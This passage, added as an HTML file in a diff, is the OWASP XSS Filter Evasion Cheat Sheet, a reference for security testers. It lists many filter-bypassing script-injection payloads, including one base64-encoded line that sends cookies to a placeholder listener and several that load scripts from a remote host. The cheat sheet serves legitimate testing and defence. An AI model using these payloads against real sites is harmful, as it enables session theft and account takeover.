@@ -1,0 +1,602 @@
+<meta charset=utf-8><meta name=viewport content='width=device-width'><meta name=color-scheme content='light dark'><meta http-equiv=Content-Security-Policy content="script-src 'none'"><style>body{font:16px/1.6 system-ui;max-width:52rem;margin:auto;padding:1rem}pre{overflow:auto}table{border-collapse:collapse}td,th{border:1px solid #888;padding:4px}</style><h1 id="xss-filter-evasion-cheat-sheet">XSS Filter Evasion Cheat Sheet</h1>
+<h2 id="introduction">Introduction</h2>
+<p>This article is a guide to Cross Site Scripting (XSS) testing for application security professionals. This cheat sheet was originally based on RSnake's seminal XSS Cheat Sheet previously at: <code>http://ha.ckers.org/xss.html</code>. Now, the OWASP Cheat Sheet Series provides users with an updated and maintained version of the document. The very first OWASP Cheat Sheet, <a href="https://cheatsheetseries.owasp.org/cheatsheets/Cross_Site_Scripting_Prevention_Cheat_Sheet.html">Cross Site Scripting Prevention</a>, was inspired by RSnake's work and we thank RSnake for the inspiration!</p>
+<h2 id="tests">Tests</h2>
+<p>This cheat sheet demonstrates that input filtering is an incomplete defense for XSS by supplying testers with a series of XSS attacks that can bypass certain XSS defensive filters.</p>
+<h3 id="basic-xss-test-without-filter-evasion">Basic XSS Test Without Filter Evasion</h3>
+<p>For this baseline test, host a script containing only <code>alert('XSS')</code> on an HTTPS endpoint you control. Replace the placeholder URL below with that script's URL:</p>
+<pre><code class="language-html">&lt;SCRIPT SRC=https://example.com/xss-test.js&gt;&lt;/SCRIPT&gt;
+</code></pre>
+<p>Use a script you have reviewed and control: <a href="https://developer.mozilla.org/en-US/docs/Web/API/HTMLScriptElement/src#security_considerations">external scripts execute in the context of the tested page</a>. A mutable third-party script can change what runs during your test.</p>
+<h3 id="xss-locator-polyglot">XSS Locator (Polyglot)</h3>
+<p>This test delivers a 'polyglot test XSS payload' that executes in multiple contexts, including HTML, script strings, JavaScript, and URLs:</p>
+<pre><code class="language-js">javascript:/*--&gt;&lt;/title&gt;&lt;/style&gt;&lt;/textarea&gt;&lt;/script&gt;&lt;/xmp&gt;
+&lt;svg/onload='+/&quot;`/+/onmouseover=1/+/[*/[]/+alert(42);//'&gt;
+</code></pre>
+<p>(Based on this <a href="https://twitter.com/garethheyes/status/997466212190781445">tweet</a> by <a href="https://twitter.com/garethheyes">Gareth Heyes</a>).</p>
+<h3 id="malformed-a-tags">Malformed A Tags</h3>
+<p>This test skips the <a href="https://developer.mozilla.org/en-US/docs/Web/HTML/Element/a#href"><code>href</code></a> attribute to demonstrate an XSS attack using event handlers:</p>
+<pre><code class="language-js">\&lt;a onmouseover=&quot;alert(document.cookie)&quot;\&gt;xxs link\&lt;/a\&gt;
+</code></pre>
+<p>Chrome automatically inserts missing quotes for you. If you encounter issues, try omitting them and Chrome will correctly place the missing quotes in URLs or scripts for you:</p>
+<pre><code class="language-js">\&lt;a onmouseover=alert(document.cookie)\&gt;xxs link\&lt;/a\&gt;
+</code></pre>
+<p>(Submitted by David Cross, Verified on Chrome)</p>
+<h3 id="malformed-img-tags">Malformed IMG Tags</h3>
+<p>This XSS method uses the relaxed rendering engine to create an XSS vector within an IMG tag (which needs to be encapsulated within quotes). We believe this approach was originally meant to correct sloppy coding and it would also make it significantly more difficult to correctly parse HTML tags:</p>
+<pre><code class="language-html">&lt;IMG &quot;&quot;&quot;&gt;&lt;SCRIPT&gt;alert(&quot;XSS&quot;)&lt;/SCRIPT&gt;&quot;\&gt;
+</code></pre>
+<p>(Originally found by Begeek, but it was cleaned up and shortened to work in all browsers)</p>
+<h3 id="fromcharcode">fromCharCode</h3>
+<p>If the system does not allow quotes of any kind, you can <code>eval()</code> a <code>fromCharCode</code> in JavaScript to create any XSS vector you need:</p>
+<pre><code class="language-html">&lt;a href=&quot;javascript:alert(String.fromCharCode(88,83,83))&quot;&gt;Click Me!&lt;/a&gt;
+</code></pre>
+<h3 id="default-src-tag-to-get-past-filters-that-check-src-domain">Default SRC Tag to Get Past Filters that Check SRC Domain</h3>
+<p>This attack will bypass most SRC domain filters. Inserting JavaScript in an event handler also applies to any HTML tag type injection using elements like Form, Iframe, Input, Embed, etc. This also allows the substitution of any relevant event for the tag type, such as <code>onblur</code> or <code>onclick</code>, providing extensive variations of the injections listed here:</p>
+<pre><code class="language-html">&lt;IMG SRC=# onmouseover=&quot;alert('xxs')&quot;&gt;
+</code></pre>
+<p>(Submitted by David Cross and edited by Abdullah Hussam)</p>
+<h3 id="default-src-tag-by-leaving-it-empty">Default SRC Tag by Leaving it Empty</h3>
+<pre><code class="language-html">&lt;IMG SRC= onmouseover=&quot;alert('xxs')&quot;&gt;
+</code></pre>
+<h3 id="default-src-tag-by-leaving-it-out-entirely">Default SRC Tag by Leaving it out Entirely</h3>
+<pre><code class="language-html">&lt;IMG onmouseover=&quot;alert('xxs')&quot;&gt;
+</code></pre>
+<h3 id="on-error-alert">On Error Alert</h3>
+<pre><code class="language-html">&lt;IMG SRC=/ onerror=&quot;alert(String.fromCharCode(88,83,83))&quot;&gt;&lt;/img&gt;
+</code></pre>
+<h3 id="img-onerror-and-javascript-alert-encode">IMG onerror and JavaScript Alert Encode</h3>
+<pre><code class="language-html">&lt;img src=x onerror=&quot;&amp;#0000106&amp;#0000097&amp;#0000118&amp;#0000097&amp;#0000115&amp;#0000099&amp;#0000114&amp;#0000105&amp;#0000112&amp;#0000116&amp;#0000058&amp;#0000097&amp;#0000108&amp;#0000101&amp;#0000114&amp;#0000116&amp;#0000040&amp;#0000039&amp;#0000088&amp;#0000083&amp;#0000083&amp;#0000039&amp;#0000041&quot;&gt;
+</code></pre>
+<h3 id="decimal-html-character-references">Decimal HTML Character References</h3>
+<p>Since XSS examples that use a <code>javascript:</code> directive inside an <code>&lt;IMG</code> tag do not work on Firefox this approach uses decimal HTML character references as a workaround:</p>
+<pre><code class="language-html">
+ &lt;a href=&quot;&amp;#106;&amp;#97;&amp;#118;&amp;#97;&amp;#115;&amp;#99;&amp;#114;&amp;#105;&amp;#112;&amp;#116;&amp;#58;&amp;#97;&amp;#108;&amp;#101;&amp;#114;&amp;#116;&amp;#40;&amp;#39;&amp;#88;&amp;#83;&amp;#83;&amp;#39;&amp;#41;&quot;&gt;Click Me!&lt;/a&gt;
+</code></pre>
+<h3 id="decimal-html-character-references-without-trailing-semicolons">Decimal HTML Character References Without Trailing Semicolons</h3>
+<p>This is often effective in bypassing XSS filters that look for the string <code>&amp;\#XX;</code>, since most people don't know about padding - which can be used up to 7 numeric characters total. This is also useful against filters that decode against strings like <code>$tmp\_string =\~ s/.\*\\&amp;\#(\\d+);.\*/$1/;</code> which incorrectly assumes a semicolon is required to terminate a HTML encoded string (This has been seen in the wild):</p>
+<pre><code class="language-html">&lt;a href=&quot;&amp;#0000106&amp;#0000097&amp;#0000118&amp;#0000097&amp;#0000115&amp;#0000099&amp;#0000114&amp;#0000105&amp;#0000112&amp;#0000116&amp;#0000058&amp;#0000097&amp;#0000108&amp;#0000101&amp;#0000114&amp;#0000116&amp;#0000040&amp;#0000039&amp;#0000088&amp;#0000083&amp;#0000083&amp;#0000039&amp;#0000041&quot;&gt;Click Me&lt;/a&gt;
+</code></pre>
+<h3 id="hexadecimal-html-character-references-without-trailing-semicolons">Hexadecimal HTML Character References Without Trailing Semicolons</h3>
+<p>This attack is also viable against the filter for the string <code>$tmp\_string=\~ s/.\*\\&amp;\#(\\d+);.\*/$1/;</code>, because it assumes that there is a numeric character following the pound symbol - which is not true with hex HTML characters:</p>
+<pre><code class="language-html">&lt;a href=&quot;&amp;#x6A&amp;#x61&amp;#x76&amp;#x61&amp;#x73&amp;#x63&amp;#x72&amp;#x69&amp;#x70&amp;#x74&amp;#x3A&amp;#x61&amp;#x6C&amp;#x65&amp;#x72&amp;#x74&amp;#x28&amp;#x27&amp;#x58&amp;#x53&amp;#x53&amp;#x27&amp;#x29&quot;&gt;Click Me&lt;/a&gt;
+</code></pre>
+<h3 id="embedded-tab">Embedded Tab</h3>
+<p>This approach breaks up the XSS attack:</p>
+<!-- markdownlint-disable MD010-->
+
+<pre><code class="language-html"> &lt;a href=&quot;jav   ascript:alert('XSS');&quot;&gt;Click Me&lt;/a&gt;
+</code></pre>
+<!-- markdownlint-enable MD010-->
+
+<h3 id="embedded-encoded-tab">Embedded Encoded Tab</h3>
+<p>This approach can also break up XSS:</p>
+<pre><code class="language-html"> &lt;a href=&quot;jav&amp;#x09;ascript:alert('XSS');&quot;&gt;Click Me&lt;/a&gt;
+</code></pre>
+<h3 id="embedded-newline-to-break-up-xss">Embedded Newline to Break Up XSS</h3>
+<p>While some defenders claim that any of the chars 09-13 (decimal) will work for this attack, this is incorrect. Only 09 (horizontal tab), 10 (newline) and 13 (carriage return) work. Examine the <a href="https://man7.org/linux/man-pages/man7/ascii.7.html">ASCII table</a> for reference. The next four XSS attack examples illustrate this vector:</p>
+<pre><code class="language-html">&lt;a href=&quot;jav&amp;#x0A;ascript:alert('XSS');&quot;&gt;Click Me&lt;/a&gt;
+</code></pre>
+<h4 id="example-1-break-up-xss-attack-with-embedded-carriage-return">Example 1: Break Up XSS Attack with Embedded Carriage Return</h4>
+<p>(Note: with the above I am making these strings longer than they have to be because the zeros could be omitted. Often I've seen filters that assume the hex and dec encoding has to be two or three characters. The real rule is 1-7 characters.):</p>
+<pre><code class="language-html">&lt;a href=&quot;jav&amp;#x0D;ascript:alert('XSS');&quot;&gt;Click Me&lt;/a&gt;
+</code></pre>
+<h4 id="example-2-break-up-javascript-directive-with-null">Example 2: Break Up JavaScript Directive with Null</h4>
+<p>Null chars also work as XSS vectors but not like above, you need to inject them directly using something like Burp Proxy or use <code>%00</code> in the URL string or if you want to write your own injection tool you can either use vim (<code>^V^@</code> will produce a null) or the following program to generate it into a text file. The null char <code>%00</code> is much more useful and helped me bypass certain real world filters with a variation on this example:</p>
+<pre><code class="language-sh">perl -e 'print &quot;&lt;IMG SRC=java\0script:alert(\&quot;XSS\&quot;)&gt;&quot;;' &gt; out
+</code></pre>
+<h4 id="example-3-spaces-and-meta-chars-before-the-javascript-in-images-for-xss">Example 3: Spaces and Meta Chars Before the JavaScript in Images for XSS</h4>
+<p>This is useful if a filter's pattern match doesn't take into account spaces in the word <code>javascript:</code>, which is correct since that won't render, but makes the false assumption that you can't have a space between the quote and the <code>javascript:</code> keyword. The actual reality is you can have any char from 1-32 in decimal:</p>
+<pre><code class="language-html">&lt;a href=&quot; &amp;#14;  javascript:alert('XSS');&quot;&gt;Click Me&lt;/a&gt;
+</code></pre>
+<h4 id="example-4-non-alpha-non-digit-xss">Example 4: Non-alpha-non-digit XSS</h4>
+<p>The Firefox HTML parser assumes a non-alpha-non-digit is not valid after an HTML keyword and therefore considers it to be a whitespace or non-valid token after an HTML tag. The problem is that some XSS filters assume that the tag they are looking for is broken up by whitespace. For example <code>\&lt;SCRIPT\\s</code> != <code>\&lt;SCRIPT/XSS\\s</code>:</p>
+<pre><code class="language-html">&lt;SCRIPT/XSS SRC=&quot;http://xss.rocks/xss.js&quot;&gt;&lt;/SCRIPT&gt;
+</code></pre>
+<p>Based on the same idea as above, however, expanded on it, using Rsnake's fuzzer. The Gecko rendering engine allows for any character other than letters, numbers or encapsulation chars (like quotes, angle brackets, etc) between the event handler and the equals sign, making it easier to bypass cross site scripting blocks. Note that this also applies to the grave accent char as seen here:</p>
+<pre><code class="language-html">&lt;BODY onload!#$%&amp;()*~+-_.,:;?@[/|\]^`=alert(&quot;XSS&quot;)&gt;
+</code></pre>
+<p>Yair Amit noted that there is a slightly different behavior between the Trident (IE) and Gecko (Firefox) rendering engines that allows just a slash between the tag and the parameter with no spaces. This could be useful in a attack if the system does not allow spaces:</p>
+<pre><code class="language-html">&lt;SCRIPT/SRC=&quot;http://xss.rocks/xss.js&quot;&gt;&lt;/SCRIPT&gt;
+</code></pre>
+<h3 id="extraneous-open-brackets">Extraneous Open Brackets</h3>
+<p>This XSS vector could defeat certain detection engines that work by checking matching pairs of open and close angle brackets then comparing the tag inside, instead of a more efficient algorithm like <a href="https://en.wikipedia.org/wiki/Boyer%E2%80%93Moore_string-search_algorithm">Boyer-Moore</a> that looks for entire string matches of the open angle bracket and associated tag (post de-obfuscation, of course). The double slash comments out the ending extraneous bracket to suppress a JavaScript error:</p>
+<pre><code class="language-html">&lt;&lt;SCRIPT&gt;alert(&quot;XSS&quot;);//\&lt;&lt;/SCRIPT&gt;
+</code></pre>
+<p>(Submitted by Franz Sedlmaier)</p>
+<h3 id="no-closing-script-tags">No Closing Script Tags</h3>
+<p>With Firefox, you don't actually need the <code>\&gt;&lt;/SCRIPT&gt;</code> portion of this XSS vector, because Firefox assumes it's safe to close the HTML tag and adds closing tags for you. Unlike the next attack, which doesn't affect Firefox, this method does not require any additional HTML below it. You can add quotes if you need to, but they're normally not needed:</p>
+<pre><code class="language-html">&lt;SCRIPT SRC=http://xss.rocks/xss.js?&lt; B &gt;
+</code></pre>
+<h3 id="protocol-resolution-in-script-tags">Protocol Resolution in Script Tags</h3>
+<p>This particular variant is partially based on Ozh's protocol resolution bypass below, and it works in IE and Edge in compatibility mode. However, this is especially useful where space is an issue, and of course, the shorter your domain, the better. The <code>.j</code> is valid, regardless of the encoding type because the browser knows it in context of a SCRIPT tag:</p>
+<pre><code class="language-html">&lt;SCRIPT SRC=//xss.rocks/.j&gt;
+</code></pre>
+<p>(Submitted by Łukasz Pilorz)</p>
+<h3 id="escaping-javascript-escapes">Escaping JavaScript Escapes</h3>
+<p>If an application is written to output some user information inside of a JavaScript (like the following: <code>&lt;SCRIPT&gt;var a="$ENV{QUERY\_STRING}";&lt;/SCRIPT&gt;</code>) and you want to inject your own JavaScript into it but the server side application escapes certain quotes, you can circumvent that by escaping their escape character. When this gets injected it will read <code>&lt;SCRIPT&gt;var a="\\\\";alert('XSS');//";&lt;/SCRIPT&gt;</code> which ends up un-escaping the double quote and causing the XSS vector to fire. The XSS locator uses this method:</p>
+<pre><code class="language-js">\&quot;;alert('XSS');//
+</code></pre>
+<p>An alternative, if correct JSON or JavaScript escaping has been applied to the embedded data but not HTML encoding, is to finish the script block and start your own:</p>
+<pre><code class="language-js">&lt;/script&gt;&lt;script&gt;alert('XSS');&lt;/script&gt;
+</code></pre>
+<h3 id="end-title-tag">End Title Tag</h3>
+<p>This is a simple XSS vector that closes <code>&lt;TITLE&gt;</code> tags, which can encapsulate the malicious cross site scripting attack:</p>
+<pre><code class="language-html">&lt;/TITLE&gt;&lt;SCRIPT&gt;alert(&quot;XSS&quot;);&lt;/SCRIPT&gt;
+</code></pre>
+<h4 id="input-image">INPUT Image</h4>
+<pre><code class="language-html">&lt;INPUT TYPE=&quot;IMAGE&quot; SRC=&quot;javascript:alert('XSS');&quot;&gt;
+</code></pre>
+<h4 id="body-image">BODY Image</h4>
+<pre><code class="language-html">&lt;BODY BACKGROUND=&quot;javascript:alert('XSS')&quot;&gt;
+</code></pre>
+<h4 id="img-lowsrc">IMG Lowsrc</h4>
+<pre><code class="language-html">&lt;IMG LOWSRC=&quot;javascript:alert('XSS')&quot;&gt;
+</code></pre>
+<h3 id="svg-object-tag">SVG Object Tag</h3>
+<pre><code class="language-js">&lt;svg/onload=alert('XSS')&gt;
+</code></pre>
+<h3 id="ecmascript-6">ECMAScript 6</h3>
+<pre><code class="language-js">Set.constructor`alert\x28document.domain\x29
+</code></pre>
+<h3 id="body-tag">BODY Tag</h3>
+<p>This attack doesn't require using any variants of <code>javascript:</code> or <code>&lt;SCRIPT...</code> to accomplish the XSS attack. Dan Crowley has noted that you can put a space before the equals sign (<code>onload=</code> != <code>onload =</code>):</p>
+<pre><code class="language-html">&lt;BODY ONLOAD=alert('XSS')&gt;
+</code></pre>
+<h4 id="attacks-using-event-handlers">Attacks Using Event Handlers</h4>
+<p>HTML event handler attributes, such as <code>onclick</code>, <code>onload</code>, and <code>onerror</code>, can execute JavaScript when triggered. These <code>on*</code> attributes can be used on almost any HTML element, and new event handlers may be introduced over time. Therefore, blocking event handlers by name is not a reliable way to prevent Cross-Site Scripting (XSS) attacks, as new or overlooked handlers may bypass such restrictions.</p>
+<p>For more information, see <a href="https://developer.mozilla.org/en-US/docs/Web/HTML/Reference/Attributes#event_handler_attributes">MDN Event Handler Attributes</a>. For effective XSS prevention techniques, refer to the <a href="https://cheatsheetseries.owasp.org/cheatsheets/Cross_Site_Scripting_Prevention_Cheat_Sheet.html">OWASP Cross Site Scripting Prevention Cheat Sheet</a>.</p>
+<h4 id="bgsound">BGSOUND</h4>
+<pre><code class="language-js">&lt;BGSOUND SRC=&quot;javascript:alert('XSS');&quot;&gt;
+</code></pre>
+<h4 id="javascript-includes">&amp; JavaScript includes</h4>
+<pre><code class="language-html">&lt;BR SIZE=&quot;&amp;{alert('XSS')}&quot;&gt;
+</code></pre>
+<h4 id="style-sheet">STYLE sheet</h4>
+<pre><code class="language-html">&lt;LINK REL=&quot;stylesheet&quot; HREF=&quot;javascript:alert('XSS');&quot;&gt;
+</code></pre>
+<h3 id="remote-style-sheet">Remote style sheet</h3>
+<p>Using something as simple as a remote style sheet you can include your XSS as the style parameter can be redefined using an embedded expression. This only works in IE. Notice that there is nothing on the page to show that there is included JavaScript. Note: With all of these remote style sheet examples they use the body tag, so it won't work unless there is some content on the page other than the vector itself, so you'll need to add a single letter to the page to make it work if it's an otherwise blank page:</p>
+<pre><code class="language-html">&lt;LINK REL=&quot;stylesheet&quot; HREF=&quot;http://xss.rocks/xss.css&quot;&gt;
+</code></pre>
+<h4 id="remote-style-sheet-part-2">Remote style sheet part 2</h4>
+<p>This works the same as above, but uses a <code>&lt;STYLE&gt;</code> tag instead of a <code>&lt;LINK&gt;</code> tag). A slight variation on this vector was used
+to hack Google Desktop. As a side note, you can remove the end <code>&lt;/STYLE&gt;</code> tag if there is HTML immediately after the vector to close it. This is useful if you cannot have either an equals sign or a slash in your cross site scripting attack, which has come up at least once in the real world:</p>
+<pre><code class="language-html">&lt;STYLE&gt;@import'http://xss.rocks/xss.css';&lt;/STYLE&gt;
+</code></pre>
+<h3 id="style-tag-using-background-image">STYLE Tag using Background-image</h3>
+<pre><code class="language-html">&lt;STYLE&gt;.XSS{background-image:url(&quot;javascript:alert('XSS')&quot;);}&lt;/STYLE&gt;&lt;A CLASS=XSS&gt;&lt;/A&gt;
+</code></pre>
+<h3 id="style-tag-using-background">STYLE Tag using Background</h3>
+<pre><code class="language-html">&lt;STYLE type=&quot;text/css&quot;&gt;BODY{background:url(&quot;javascript:alert('XSS')&quot;)}&lt;/STYLE&gt;
+&lt;STYLE type=&quot;text/css&quot;&gt;BODY{background:url(&quot;&lt;javascript:alert&gt;('XSS')&quot;)}&lt;/STYLE&gt;
+</code></pre>
+<h3 id="us-ascii-encoding">US-ASCII Encoding</h3>
+<p>This attack uses malformed ASCII encoding with 7 bits instead of 8. This XSS method may bypass many content filters but it only works if the host transmits in US-ASCII encoding or if you set the encoding yourself. This is more useful against web application firewall (WAF) XSS evasion than it is server side filter evasion. Apache Tomcat is the only known server that by default still transmits in US-ASCII encoding.</p>
+<pre><code class="language-js">¼script¾alert(¢XSS¢)¼/script¾
+</code></pre>
+<h3 id="meta">META</h3>
+<p>The odd thing about meta refresh is that it doesn't send a referrer in the header - so it can be used for certain types of attacks where you need to get rid of referring URLs:</p>
+<pre><code class="language-html">&lt;META HTTP-EQUIV=&quot;refresh&quot; CONTENT=&quot;0;url=javascript:alert('XSS');&quot;&gt;
+</code></pre>
+<h4 id="meta-using-data">META using Data</h4>
+<p>Directive URL scheme. This attack method is nice because it also doesn't have anything visible that has the word SCRIPT or the JavaScript directive in it, because it utilizes base64 encoding. Please see <a href="https://datatracker.ietf.org/doc/html/rfc2397">RFC 2397</a> for more details.</p>
+<pre><code class="language-html">&lt;META HTTP-EQUIV=&quot;refresh&quot; CONTENT=&quot;0;url=data:text/html base64,PHNjcmlwdD5hbGVydCgnWFNTJyk8L3NjcmlwdD4K&quot;&gt;
+</code></pre>
+<h4 id="meta-with-additional-url-parameter">META with Additional URL Parameter</h4>
+<p>If the target website attempts to see if the URL contains <code>&lt;http://&gt;;</code> at the beginning you can evade this filter rule with the following technique:</p>
+<pre><code class="language-html">&lt;META HTTP-EQUIV=&quot;refresh&quot; CONTENT=&quot;0; URL=http://;URL=javascript:alert('XSS');&quot;&gt;
+</code></pre>
+<p>(Submitted by Moritz Naumann)</p>
+<h3 id="iframe">IFRAME</h3>
+<p>If iFrames are allowed there are a lot of other XSS problems as well:</p>
+<pre><code class="language-html">&lt;IFRAME SRC=&quot;javascript:alert('XSS');&quot;&gt;&lt;/IFRAME&gt;
+</code></pre>
+<h3 id="iframe-event-based">IFRAME Event Based</h3>
+<p>IFrames and most other elements can use event based mayhem like the following:</p>
+<pre><code class="language-html">&lt;IFRAME SRC=# onmouseover=&quot;alert(document.cookie)&quot;&gt;&lt;/IFRAME&gt;
+</code></pre>
+<p>(Submitted by: David Cross)</p>
+<h3 id="frame">FRAME</h3>
+<p>Frames have the same sorts of XSS problems as iFrames</p>
+<pre><code class="language-html">&lt;FRAMESET&gt;&lt;FRAME SRC=&quot;javascript:alert('XSS');&quot;&gt;&lt;/FRAMESET&gt;
+</code></pre>
+<h3 id="table">TABLE</h3>
+<pre><code class="language-html">&lt;TABLE BACKGROUND=&quot;javascript:alert('XSS')&quot;&gt;
+</code></pre>
+<h4 id="td">TD</h4>
+<p>Just like above, TD's are vulnerable to BACKGROUNDs containing JavaScript XSS vectors:</p>
+<pre><code class="language-html">&lt;TABLE&gt;&lt;TD BACKGROUND=&quot;javascript:alert('XSS')&quot;&gt;
+</code></pre>
+<h3 id="div">DIV</h3>
+<h4 id="div-background-image">DIV Background-image</h4>
+<pre><code class="language-html">&lt;DIV STYLE=&quot;background-image: url(javascript:alert('XSS'))&quot;&gt;
+</code></pre>
+<h4 id="div-background-image-with-unicode-xss-exploit">DIV Background-image with Unicode XSS Exploit</h4>
+<p>This has been modified slightly to obfuscate the URL parameter:</p>
+<pre><code class="language-html">&lt;DIV STYLE=&quot;background-image:\0075\0072\006C\0028'\006a\0061\0076\0061\0073\0063\0072\0069\0070\0074\003a\0061\006c\0065\0072\0074\0028.1027\0058.1053\0053\0027\0029'\0029&quot;&gt;
+</code></pre>
+<p>(Original vulnerability was found by Renaud Lifchitz as a vulnerability in Hotmail)</p>
+<h3 id="object-tag">OBJECT Tag</h3>
+<p>If the system allows objects, you can also inject virus payloads that can infect the users, etc with the APPLET tag. The linked file is actually an HTML file that can contain your XSS:</p>
+<pre><code class="language-html">&lt;OBJECT TYPE=&quot;text/x-scriptlet&quot; DATA=&quot;http://xss.rocks/scriptlet.html&quot;&gt;&lt;/OBJECT&gt;
+</code></pre>
+<h3 id="embed-svg-which-contains-xss-vector">EMBED SVG Which Contains XSS Vector</h3>
+<p>This attack only works in Firefox:</p>
+<pre><code class="language-html">&lt;EMBED SRC=&quot;data:image/svg+xml;base64,PHN2ZyB4bWxuczpzdmc9Imh0dH A6Ly93d3cudzMub3JnLzIwMDAvc3ZnIiB4bWxucz0iaHR0cDovL3d3dy53My5vcmcv MjAwMC9zdmciIHhtbG5zOnhsaW5rPSJodHRwOi8vd3d3LnczLm9yZy8xOTk5L3hs aW5rIiB2ZXJzaW9uPSIxLjAiIHg9IjAiIHk9IjAiIHdpZHRoPSIxOTQiIGhlaWdodD0iMjAw IiBpZD0ieHNzIj48c2NyaXB0IHR5cGU9InRleHQvZWNtYXNjcmlwdCI+YWxlcnQoIlh TUyIpOzwvc2NyaXB0Pjwvc3ZnPg==&quot; type=&quot;image/svg+xml&quot; AllowScriptAccess=&quot;always&quot;&gt;&lt;/EMBED&gt;
+</code></pre>
+<p>(Thanks to nEUrOO for this one)</p>
+<h3 id="assuming-you-can-only-fit-in-a-few-characters-and-it-filters-against-js">Assuming you can only fit in a few characters and it filters against <code>.js</code></h3>
+<p>This attack allows you to rename your JavaScript file to an image as an XSS vector:</p>
+<pre><code class="language-html">&lt;SCRIPT SRC=&quot;http://xss.rocks/xss.jpg&quot;&gt;&lt;/SCRIPT&gt;
+</code></pre>
+<h3 id="xss-using-html-quote-encapsulation">XSS Using HTML Quote Encapsulation</h3>
+<p>This attack was originally tested in IE so your mileage may vary. For performing XSS on sites that allow <code>&lt;SCRIPT&gt;</code> but don't allow <code>&lt;SCRIPT SRC...</code> by way of a regex filter <code>/\&lt;script\[^\&gt;\]+src/i</code>, do the following:</p>
+<pre><code class="language-html">&lt;SCRIPT a=&quot;&gt;&quot; SRC=&quot;httx://xss.rocks/xss.js&quot;&gt;&lt;/SCRIPT&gt;
+</code></pre>
+<p>If you are performing XSS on sites that allow <code>&lt;SCRIPT&gt;</code> but don't allow <code>\&lt;script src...</code> due to a regex filter that does <code>/\&lt;script((\\s+\\w+(\\s\*=\\s\*(?:"(.)\*?"|'(.)\*?'|\[^'"\&gt;\\s\]+))?)+\\s\*|\\s\*)src/i</code> (This is an important one, because this regex has been seen in the wild):</p>
+<pre><code class="language-html">&lt;SCRIPT =&quot;&gt;&quot; SRC=&quot;httx://xss.rocks/xss.js&quot;&gt;&lt;/SCRIPT&gt;
+</code></pre>
+<p>Another XSS to evade the same filter: <code>/\&lt;script((\\s+\\w+(\\s\*=\\s\*(?:"(.)\*?"|'(.)\*?'|\[^'"\&gt;\\s\]+))?)+\\s\*|\\s\*)src/i</code>:</p>
+<pre><code class="language-html">&lt;SCRIPT a=&quot;&gt;&quot; '' SRC=&quot;httx://xss.rocks/xss.js&quot;&gt;&lt;/SCRIPT&gt;
+</code></pre>
+<p>Yet another XSS that evades the same filter: <code>/\&lt;script((\\s+\\w+(\\s\*=\\s\*(?:"(.)\*?"|'(.)\*?'|\[^'"\&gt;\\s\]+))?)+\\s\*|\\s\*)src/i</code></p>
+<p>Generally, we are not discussing mitigation techniques, but the only thing that stops this XSS example is, if you still want to allow <code>&lt;SCRIPT&gt;</code> tags but not remote script is a state machine (and of course there are other ways to get around this if they allow <code>&lt;SCRIPT&gt;</code> tags), use this:</p>
+<pre><code class="language-html">&lt;SCRIPT &quot;a='&gt;'&quot; SRC=&quot;httx://xss.rocks/xss.js&quot;&gt;&lt;/SCRIPT&gt;
+</code></pre>
+<p>And one last XSS attack to evade, <code>/\&lt;script((\\s+\\w+(\\s\*=\\s\*(?:"(.)\*?"|'(.)\*?'|\[^'"\&gt;\\s\]+))?)+\\s\*|\\s\*)src/i</code> using grave accents (again, doesn't work in Firefox):</p>
+<!-- markdownlint-disable MD038-->
+
+<pre><code class="language-html">&lt;SCRIPT a=`&gt;` SRC=&quot;httx://xss.rocks/xss.js&quot;&gt;&lt;/SCRIPT&gt;
+</code></pre>
+<!-- markdownlint-enable MD038-->
+
+<p>Here's an XSS example which works if the regex won't catch a matching pair of quotes but instead will find any quotes to terminate a parameter string improperly:</p>
+<pre><code class="language-html">&lt;SCRIPT a=&quot;&gt;'&gt;&quot; SRC=&quot;httx://xss.rocks/xss.js&quot;&gt;&lt;/SCRIPT&gt;
+</code></pre>
+<p>This XSS still worries me, as it would be nearly impossible to stop this without blocking all active content:</p>
+<pre><code class="language-html">&lt;SCRIPT&gt;document.write(&quot;&lt;SCRI&quot;);&lt;/SCRIPT&gt;PT SRC=&quot;httx://xss.rocks/xss.js&quot;&gt;&lt;/SCRIPT&gt;
+</code></pre>
+<h3 id="url-string-evasion">URL String Evasion</h3>
+<p>The following attacks work if <code>http://www.google.com/</code> is programmatically disallowed:</p>
+<h4 id="ip-versus-hostname">IP Versus Hostname</h4>
+<pre><code class="language-html">&lt;A HREF=&quot;http://66.102.7.147/&quot;&gt;XSS&lt;/A&gt;
+</code></pre>
+<h4 id="url-encoding">URL Encoding</h4>
+<pre><code class="language-html">&lt;A HREF=&quot;http://%77%77%77%2E%67%6F%6F%67%6C%65%2E%63%6F%6D&quot;&gt;XSS&lt;/A&gt;
+</code></pre>
+<h4 id="dword-encoding">DWORD Encoding</h4>
+<p>Note: there are other of variations of DWORD encoding - see the IP Obfuscation calculator below for more details:</p>
+<pre><code class="language-html">&lt;A HREF=&quot;http://1113982867/&quot;&gt;XSS&lt;/A&gt;
+</code></pre>
+<h4 id="hex-encoding">Hex Encoding</h4>
+<p>The total size of each number allowed is somewhere in the neighborhood of 240 total characters as you can see on the second digit, and since the hex number is between 0 and F the leading zero on the third hex quote is not required:</p>
+<pre><code class="language-html">&lt;A HREF=&quot;http://0x42.0x0000066.0x7.0x93/&quot;&gt;XSS&lt;/A&gt;
+</code></pre>
+<h4 id="octal-encoding">Octal Encoding</h4>
+<p>Again padding is allowed, although you must keep it above 4 total characters per class - as in class A, class B, etc:</p>
+<pre><code class="language-html">&lt;A HREF=&quot;http://0102.0146.0007.00000223/&quot;&gt;XSS&lt;/A&gt;
+</code></pre>
+<h4 id="base64-encoding">Base64 Encoding</h4>
+<pre><code class="language-html">&lt;img onload=&quot;eval(atob('ZG9jdW1lbnQubG9jYXRpb249Imh0dHA6Ly9saXN0ZXJuSVAvIitkb2N1bWVudC5jb29raWU='))&quot;&gt;
+</code></pre>
+<h4 id="mixed-encoding">Mixed Encoding</h4>
+<p>Let's mix and match base encoding and throw in some tabs and newlines (why browsers allow this, I'll never know). The tabs and newlines only work if this is encapsulated with quotes:</p>
+<!-- markdownlint-disable MD010-->
+
+<pre><code class="language-html">&lt;A HREF=&quot;h
+tt  p://6   6.000146.0x7.147/&quot;&gt;XSS&lt;/A&gt;
+</code></pre>
+<!-- markdownlint-enable MD010-->
+
+<h4 id="protocol-resolution-bypass">Protocol Resolution Bypass</h4>
+<p><code>//</code> translates to <code>http://</code>, which saves a few more bytes. This is really handy when space is an issue too (two less characters can go a long way) and can easily bypass regex like <code>(ht|f)tp(s)?://</code> (thanks to Ozh for part of this one). You can also change the <code>//</code> to <code>\\\\</code>. You do need to keep the slashes in place, however, otherwise this will be interpreted as a relative path URL:</p>
